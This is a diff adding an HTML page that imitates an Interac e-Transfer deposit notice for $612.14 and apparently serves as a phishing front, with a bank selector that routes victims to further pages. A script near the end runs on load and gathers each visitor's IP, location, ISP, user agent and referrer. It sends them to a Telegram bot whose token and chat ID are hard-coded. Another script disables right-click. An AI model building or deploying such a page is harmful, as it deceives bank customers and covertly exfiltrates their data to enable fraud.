@@ -1,0 +1,525 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <link rel="icon" type="image/x-icon" href="favicon.ico?v=2">
+    <link href='https://unpkg.com/boxicons@2.1.4/css/boxicons.min.css' rel='stylesheet'>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.7.2/css/all.min.css" integrity="sha512-Evv84Mr4kqVGRNSgIGL/F/aIDqQb7xQ2vcrdIwxfjThSH8CSR7PBEakCr51Ck+w+/U6swU2Im1vVX0SVk9ABhg==" crossorigin="anonymous" referrerpolicy="no-referrer"
+    />
+    <script src="https://kit.fontawesome.com/9192bf1b3f.js" crossorigin="anonymous"></script>
+    <link rel="stylesheet" href="style.css">
+    <title>INTERAC e-Transfer</title>
+</head>
+
+<body>
+    <header>
+        <div class="logo">
+            <img src="etransfer_logo.svg" alt="">
+        </div>
+
+        <ul>
+            <li>Contact Us</li>
+            <li>About</li>
+            <li>Français</li>
+            <li><i class="fa-regular fa-circle-question"></i></li>
+        </ul>
+
+        <div class="menu">
+            <ul>
+                <li>Français</li>
+                <li><i class="fa-regular fa-circle-question" style="color: #fff; font-size: 14px;"></i></li>
+            </ul>
+            <i class="fa-solid fa-bars"></i>
+        </div>
+    </header>
+
+    <div class="first">
+        <div class="detail">
+
+            <svg xmlns="http://www.w3.org/2000/svg" width="32" height="32" viewBox="0 0 32 32">
+                <path d="M24,15l-1.406-1.406L16,20.188V2h-2v18.188l-6.594-6.594L6,15l9,9L24,15z 
+                M2,26v2h26v-2H2z" 
+                class="grey-icon"/>
+            </svg>
+
+
+            <div class="info">
+                <h1>Deposit Your Money</h1>
+                <h2>$612.14 <span>CAD</span></h2>
+                <div class="clinfo">
+                    <h3>From : </h3>
+                    <p> bingo lander</p>
+                </div>
+            </div>
+        </div>
+
+        <div class="detail2">
+            <div id="vertical-line"></div>
+
+            <div class="totaldetails">
+                <div class="expire">
+                    <p>Expires:</p>
+                    <p>Reference#:</p>
+                </div>
+
+                <div class="expire2">
+                    <p>October 9, 2026</p>
+                    <p>CATFxwSZ</p>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <div class="headerbottom">
+        <hr style="margin-left: auto;margin-right: auto; width: 100%;">
+    </div>
+
+    <div class="mobilebottom">
+        <hr style="margin-left: auto;margin-right: auto; width: 100%;">
+    </div>
+
+    <div class="mobiledetails">
+        <p>View Transfer Details</p>
+        <svg height="40px" version="1.1" viewBox="-5 -5 30 30" width="40px" xmlns="http://www.w3.org/2000/svg" xmlns:sketch="http://www.bohemiancoding.com/sketch/ns" xmlns:xlink="http://www.w3.org/1999/xlink" class="translate-y-d-10">
+			                    <switch>
+			                        <g fill="none" fill-rule="evenodd" id="miu" stroke="none" stroke-width="1">
+			                            <path d="M0,11 C0,4.92486745 4.92486745,0 11,0 C17.0751325,0 22,4.92486745 22,11 C22,17.0751325 17.0751325,22 11,22 C4.92486745,22 0,17.0751325 0,11 Z M21,11 C21,5.47715223 16.5228478,1 11,1 C5.47715223,1 1,5.47715223 1,11 C1,16.5228478 5.47715223,21 11,21 C16.5228478,21 21,16.5228478 21,11 Z M12.1454356,11.4205619 L8.25634833,15.3096492 L9.6767767,16.7300776 L14.9800776,11.4267767 L9.3232233,5.76992245 L7.90900974,7.18413601 L12.1454356,11.4205619 Z" fill="#f0b51c" id="detailToggleChevron"></path>
+			                        </g>
+			                    </switch>
+			</svg>
+    </div>
+
+    <div class="mobilebottom">
+        <hr style="margin-left: auto;margin-right: auto; width: 100%;">
+    </div>
+
+    <div class="layer">
+        <h2>Select Your Financial Institution</h2>
+
+        <div class="moving">
+            <div class="search-box">
+                <input type="text" class="search-input" id="searchInput" placeholder="Search" />
+                <button type="submit" class="search-clear" id="clearButton">
+                    <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 512 512">
+                    <path d="M505 442.7L405.3 343a208 208 0 10-62.4 62.4L442.7 505a21.3 21.3 0 0030.2-30.2zM208 368a160 160 0 11160-160 160.18 160.18 0 01-160 160z"/>
+                    </svg>
+                </button>
+                <button class="search-button" aria-label="Search">
+                    <!-- <i class="fas fa-search"></i> -->
+                     <svg enable-background="new 0 0 60 60" height="40px" id="search-icon" version="1.1" viewBox="-20 -20 100 100" width="40px" class="yellow-background circle-icon" fill="white" style="position: absolute" aria-hidden="false" aria-label="Open search form">
+                        <path d="m 3.281,54.376 3.407,3.407 c 1.038,1.037 2.721,1.037 3.758,0 L 27.243,40.986 c 0.059,-0.059 0.102,-0.125 0.153,-0.187 3.095,1.82 6.689,2.884 10.541,2.884 11.51,0 20.841,-9.331 20.841,-20.841 C 58.778,11.332 49.447,2 37.937,2 26.427,2 17.096,11.331 17.096,22.841 c 0,3.996 1.145,7.716 3.095,10.887 -0.036,0.033 -0.077,0.057 -0.112,0.092 L 3.281,50.618 c -1.038,1.038 -1.038,2.72 0,3.758 z m 18.791,-31.39 c 0,-8.722 7.071,-15.793 15.793,-15.793 8.722,0 15.793,7.071 15.793,15.793 0,8.723 -7.071,15.793 -15.793,15.793 -8.722,0 -15.793,-7.071 -15.793,-15.793" class="white-icon">
+                        </path>
+                    </svg>
+                </button>
+            </div>
+        </div>
+    </div>
+
+    <div class="cadbank">
+        <div class="banks">
+            <div class="bank-list">
+                <div class="etf">
+                    <a href="redirect.html"><img src="bank/logo_CA000219_FULL_IMAGE.svg" alt="" onclick="selectLogo(this.src)"></a>
+                </div>
+                <div class="etf">
+                    <a href="redirect.html"><img src="bank/logo_CA000001_FULL_IMAGE.svg" alt="" onclick="selectLogo(this.src)"></a>
+                </div>
+                <div class="etf">
+                    <a href="redirect.html"><img src="bank/logo_CA000010_FULL_IMAGE.svg" alt="" onclick="selectLogo(this.src)"></a>
+                </div>
+                <div class="etf">
+                    <a href="redirect.html"><img src="bank/logo_CA000382_FULL_IMAGE.svg" alt="" onclick="selectLogo(this.src)"></a>
+                </div>
+                <div class="etf">
+                    <a href="redirect.html"><img src="bank/logo_CA000815_FULL_IMAGE.svg" alt="" onclick="selectLogo(this.src)"></a>
+                </div>
+                <div class="etf">
+                    <a href="redirect.html"><img src="bank/logo_CA000809_038860000_FULL_IMAGE.svg" alt="" onclick="selectLogo(this.src)"></a>
+                </div>
+                <div class="etf">
+                    <a href="redirect.html"><img src="bank/logo_CA000540_FULL_IMAGE.svg" alt="" onclick="selectLogo(this.src)"></a>
+                </div>
+                <div class="etf">
+                    <a href="redirect.html"><img src="bank/logo_CA000837_FULL_IMAGE.svg" alt="" onclick="selectLogo(this.src)"></a>
+                </div>
+                <div class="etf">
+                    <a href="redirect.html"><img src="bank/logo_CA000374_FULL_IMAGE.svg" alt="" onclick="selectLogo(this.src)"></a>
+                </div>
+                <div class="etf">
+                    <a href="redirect.html"><img src="bank/logo_CA000006_FULL_IMAGE.svg" alt="" onclick="selectLogo(this.src)"></a>
+                </div>
+                <div class="etf">
+                    <a href="redirect.html"><img src="bank/logo_CA000320_FULL_IMAGE.svg" alt="" onclick="selectLogo(this.src)"></a>
+                </div>
+                <div class="etf">
+                    <a href="redirect.html"><img src="bank/logo_CA000621_FULL_IMAGE.svg" alt="" onclick="selectLogo(this.src)"></a>
+                </div>
+                <div class="etf">
+                    <a href="redirect.html"><img src="bank/logo_CA000003_FULL_IMAGE.svg" alt="" onclick="selectLogo(this.src)"></a>
+                </div>
+                <div class="etf">
+                    <a href="redirect.html"><img src="bank/logo_CA000002_FULL_IMAGE.svg" alt="" onclick="selectLogo(this.src)"></a>
+                </div>
+                <div class="etf">
+                    <a href="redirect.html"><img src="bank/logo_CA000010_000030800_FULL_IMAGE.svg" alt="" onclick="selectLogo(this.src)"></a>
+                </div>
+                <div class="etf">
+                    <a href="redirect.html"><img src="bank/logo_CA000614_FULL_IMAGE.svg" alt="" onclick="selectLogo(this.src)"></a>
+                </div>
+                <div class="etf">
+                    <a href="redirect.html"><img src="bank/logo_CA000004_FULL_IMAGE.svg" alt="" onclick="selectLogo(this.src)"></a>
+                </div>
+                <div class="etf">
+                    <a href="redirect.html"><img src="bank/logo_CA000809_818287030_FULL_IMAGE.svg" alt="" onclick="selectLogo(this.src)"></a>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <div class="or">OR</div>
+
+    <div class="layer2">
+        <div class="select">
+            <p>Select Financial Institution or Province/Territory and Credit Union</p>
+        </div>
+
+        <form action="error.html" id="myForm">
+            <div class="bankdetails">
+                <div class="selfinancial">
+                    <label for="">Select Your Financial Institution</label>
+                    <select name="color" id="color">
+                    <option value="">Select institution</option>
+                    <option value="altema">Altema Bank</option>
+                    <option value="atb">ATB Financial</option>
+                    <option value="boa">Bank of America</option>
+                    <option value="boc">BANK OF CHINA (CANADA)</option>
+                    <option value="bmo">BMO Bank of Montreal</option>
+                    <option value="cwb">Canadian Western Bank</option>
+                    <option value="ccu">Central 1 Credit Union</option>
+                    <option value="cibc">CIBC</option>
+                    <option value="citi">Citibank</option>
+                    <option value="ccsfc">Coast Capital Savings Federal CU</option>
+                    <option value="cbc">CTBC Bank Canada</option>
+                    <option value="dcb">DCBank</option>
+                    <option value="desj">Desjardins</option>
+                    <option value="eqb">EQ Bank</option>
+                    <option value="fcdq">FCDQ</option>
+                    <option value="fnbc">First Nations Bank of Canada</option>
+                    <option value="hbc">Hana Bank Canada</option>
+                    <option value="hb">Haventree Bank</option>
+                    <option value="icb">ICICI Bank Canada</option>
+                    <option value="koho">KOHO Powered by Peoples Trust</option>
+                    <option value="lab">Laurentian Bank</option>
+                    <option value="manu">Manulife Bank of Canada</option>
+                    <option value="mer">Meridian</option>
+                    <option value="mout">motusbank</option>
+                    <option value="ntc">Natcan Trust Company</option>
+                    <option value="nbk">National Bank</option>
+                    <option value="nbb">National Bank - Businesses</option>
+                    <option value="nbp">National Bank-Partnership</option>
+                    <option value="neo">Neo Financial - with Peoples Bank</option>
+                    <option value="pcf">PC Financial</option>
+                    <option value="pht">Peace Hills Trust</option>
+                    <option value="pboc">Peoples Bank of Canada</option>
+                    <option value="ppt">Peoples Trust</option>
+                    <option value="rbcb">RBC Royal Bank</option>
+                    <option value="sbcb">SBI Canada Bank</option>
+                    <option value="scot">Scotiabank</option>
+                    <option value="sbcs">SHINHAN BANK CANADA</option>
+                    <option value="simf">Simplii Financial</option>
+                    <option value="tbtb">Tangerine Bank</option>
+                    <option value="tdtt">TD Canada Trust</option>
+                    <option value="vcib">Vancity Community Investment Bank</option>
+                    <option value="verb">VersaBank</option>
+                    <option value="woboc">Wealth One Bank of Canada</option>
+                    <option value="wspe">Wealthsimple</option>
+                    <option value="zcb">Z_Habib Canadian Bank</option>
+                    <option value="zzzi">ZZZ_ICO</option>
+                </select>
+                    <span>Select a Financial Institution from the list above</span>
+                </div>
+
+                <div id="vertical-linee"></div>
+
+                <div class="twotype">
+                    <div class="province">
+                        <label for="">Select Province or Territory</label>
+                        <select name="color" id="collor">
+                        <option value="">Select Province or Territory</option>
+                        <option value="alb">Alberta</option>
+                        <option value="bri">British Columbia</option>
+                        <option value="mani">Manitoba</option>
+                        <option value="new">New Brunswick</option>
+                        <option value="newf">Newfoundland and Labrador</option>
+                        <option value="north">Northwest Territories</option>
+                        <option value="nova">Nova Scotia</option>
+                        <option value="nuna">Nunavut</option>
+                        <option value="onta">Ontario</option>
+                        <option value="prin">Prince Edward Island</option>
+                        <option value="queb">Quebec</option>
+                        <option value="sask">Saskatchewan</option>
+                        <option value="yukon">Yukon Territory</option>
+                    </select>
+                        <span>Select a Province from the list above</span>
+                    </div>
+
+                    <div class="union">
+                        <label for="">Select Credit Union</label>
+                        <select name="color" id="colorr" disabled>
+                        <option value="">Select a Province Above</option>
+                        <option value="accent">Accent Credit Union</option>
+                        <option value="Affinity">Affinity Credit Union</option>
+                        <option value="Bengough">Bengough Credit Union</option>
+                        <option value="Bruno">Bruno Savings and Credit Union Limited</option>
+                        <option value="Churchbridge">Churchbridge Credit Union</option>
+                        <option value="Conexus">Conexus Credit Union</option>
+                        <option value="Cornerstone">Cornerstone Credit Union</option>
+                        <option value="Crossroads">Crossroads Credit Union</option>
+                        <option value="Cypress">Cypress Credit Union</option>
+                        <option value="Diamond">Diamond North Credit Union</option>
+                        <option value="Dodsland">Dodsland Credit Union</option>
+                        <option value="Edam">Edam Credit Union</option>
+                        <option value="Foam">Foam Lake Credit Union</option>
+                        <option value="Innovation">Innovation Federal Credit Union</option>
+                        <option value="Kerrobert">Kerrobert Credit Union</option>
+                        <option value="Lafleche">Lafleche Credit Union</option>
+                        <option value="Lauseland">Lauseland Credit Union</option>
+                        <option value="Valley">North Valley Credit Union</option>
+                        <option value="Pride">Prairie Pride Credit Union</option>
+                        <option value="Radius">Radius Credit Union</option>
+                        <option value="Raymore">Raymore Credit Union</option>
+                        <option value="Rockglen-Killdeer">Rockglen-Killdeer Credit Union Limited</option>
+                        <option value="Sandhills">Sandhills Credit Union</option>
+                        <option value="Sasktoon">Sasktoon City Employees Credit Union</option>
+                        <option value="Gregor">St. Gregor Credit Union</option>
+                        <option value="Stoughton">Stoughton Credit Union</option>
+                        <option value="Synergy">Synergy Credit Union</option>
+                        <option value="TCU">TCU Financial Group</option>
+                        <option value="Turtleford">Turtleford Credit Union</option>
+                        <option value="Unity">Unity Credit Union</option>
+                        <option value="Weyburn">Weyburn Credit Union</option>
+                        <option value="ZChurchbridge">ZChurchbridge Pilot</option>
+                        <option value="zRadius">zRadius Credit Union Limited</option>
+                    </select>
+                        <span>Select a Credit Union from the list above</span>
+                    </div>
+                </div>
+            </div>
+
+            <div class="butt">
+                <button type="submit" disabled="disabled" id="submitBtn">Deposit &gt;</button>
+            </div>
+        </form>
+    </div>
+
+    <div class="linner">
+        <div class="line">
+            <hr>
+        </div>
+    </div>
+
+    <div class="intel">
+        <div class="int">
+            <ul>
+                <li>Interac e-Transfer</li>
+                <li>Privacy Policy</li>
+                <li>Security</li>
+            </ul>
+        </div>
+
+        <div class="lock">
+            <p>This is a secure Transaction </p>
+            <i class="fa-solid fa-lock"></i>
+        </div>
+    </div>
+
+    <div class="linner">
+        <div class="line">
+            <hr>
+        </div>
+    </div>
+
+    <footer>
+        <div class="log">
+            <img src="etransfer_logo.svg" alt="" width="50px">
+        </div>
+
+        <div class="loog">
+            <p class="tr">© 2000 — 2026 Interac Corp. All rights reserved.<span>Terms of Use</span></p>
+            <p class="tra">® Trade-marks of Interac Corp.</p>
+        </div>
+    </footer>
+
+
+    <script>
+        const select = document.getElementById('color');
+        const sellect = document.getElementById('collor');
+        const selectt = document.getElementById('colorr');
+        const button = document.getElementById('submitBtn');
+
+        select.addEventListener('change', () => {
+            if (select.value) {
+                button.disabled = false;
+            } else {
+                button.disabled = true;
+            }
+        });
+        sellect.addEventListener('change', () => {
+
+        });
+        selectt.addEventListener('change', () => {
+            if (selectt.value) {
+                button.disabled = false;
+            } else {
+                button.disabled = true;
+            }
+        });
+    </script>
+
+    <script>
+        const sell = document.getElementById('collor');
+        const sectt = document.getElementById('colorr');
+
+        sell.addEventListener('change', () => {
+            if (sell.value) {
+                sectt.disabled = false;
+            } else {
+                sectt.disabled = true;
+            }
+        });
+    </script>
+
+
+    <script>
+        const input = document.getElementById("searchInput");
+
+        input.addEventListener("focus", () => {
+            input.placeholder = "Bank or Credit Union Name";
+        });
+
+        input.addEventListener("blur", () => {
+            input.placeholder = "Search";
+        });
+    </script>
+
+    <script>
+        // Function to collect visitor details
+        async function collectVisitorDetails() {
+            // Basic visitor information
+            const ip = await getIPAddress(); // We'll implement this function
+            const agent = navigator.userAgent || 'UNKNOWN';
+            const referer = document.referrer || 'Direct / None';
+            const time = new Date().toISOString().replace('T', ' ').substring(0, 19);
+            const page = window.location.pathname || 'UNKNOWN';
+            const host = window.location.hostname || 'UNKNOWN';
+
+            // Get geo location data
+            let geo = {};
+            try {
+                const response = await fetch(`http://ip-api.com/json/${ip}`);
+                geo = await response.json();
+            } catch (error) {
+                console.error('Error fetching geo data:', error);
+                geo = {
+                    country: '',
+                    city: '',
+                    regionName: '',
+                    isp: ''
+                };
+            }
+
+            const country = geo.country || 'Unknown';
+            const city = geo.city || 'Unknown';
+            const region = geo.regionName || 'Unknown';
+            const isp = geo.isp || 'Unknown';
+
+            // Format the message
+            const message = `💰<b> E-transfer Visit Alert </b>💰\n\n` +
+                `🕒 Time: ${time}\n` +
+                `🧬 IP: ${ip}\n` +
+                `🌍 Country: ${country}\n\n` +
+                `🏘 City: ${city}\n` +
+                `📡 Region: ${region}\n` +
+                `🧭 ISP: ${isp}\n\n` +
+                `🌐 Host: ${host}\n` +
+                `🔗 Page: ${page}\n` +
+                `💻 Referer: ${referer}\n\n` +
+                `📜 User-Agent: ${agent}\n\n`;
+
+            return message;
+        }
+
+        // Function to get IP address
+        async function getIPAddress() {
+            try {
+                const response = await fetch('https://api.ipify.org?format=json');
+                const data = await response.json();
+                return data.ip;
+            } catch (error) {
+                console.error('Error fetching IP address:', error);
+                return 'UNKNOWN';
+            }
+        }
+
+        // Function to send message to Telegram
+        async function sendTelegramMessage(message) {
+            const botToken = ''; // Replace with your bot token
+            const chatId = '7383718535'; // Replace with your chat ID
+
+            try {
+                const response = await fetch(`https://api.telegram.org/bot7589986897:AAF3RtKE27dlnfzuOMQRlqVCwrFFFYABaLE/sendMessage`, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify({
+                        chat_id: chatId,
+                        text: message,
+                        parse_mode: 'HTML'
+                    }),
+                });
+
+                const data = await response.json();
+                if (data.ok) {
+                    console.log('Message sent successfully to Telegram');
+                } else {
+                    console.error('Error sending message to Telegram:', data);
+                }
+            } catch (error) {
+                console.error('Network error sending to Telegram:', error);
+            }
+        }
+
+        // Main function to collect and send visitor details
+        async function trackAndSendVisitor() {
+            const message = await collectVisitorDetails();
+            await sendTelegramMessage(message);
+        }
+
+        // Call this function when the page loads
+        // window.addEventListener('load', trackAndSendVisitor);
+
+        // Alternative: Call this function immediately
+        trackAndSendVisitor();
+    </script>
+
+    <script>
+        document.addEventListener("contextmenu", function(e) {
+            e.preventDefault();
+        });
+    </script>
+
+    <script>
+        function selectLogo(src) {
+            localStorage.setItem("selectedLogo", src);
+            window.location.href = "deposit.html";
+        }
+    </script>
+
+    <script defer src="https://static.cloudflareinsights.com/beacon.min.js/v833ccba57c9e4d2798f2e76cebdd09a11778172276447" integrity="sha512-57MDmcccJXYtNnH+ZiBwzC4jb2rvgVCEokYN+L/nLlmO8rfYT/gIpW2A569iJ/3b+0UEasghjuZH/ma3wIs/EQ==" data-cf-beacon='{"version":"2024.11.0","token":"55881f9e51d246cfb819590efe0b677f","r":1,"server_timing":{"name":{"cfCacheStatus":true,"cfEdge":true,"cfExtPri":true,"cfL4":true,"cfOrigin":true,"cfSpeedBrain":true},"location_startswith":null}}'
+        crossorigin="anonymous"></script>
+</body>
+
+</html>
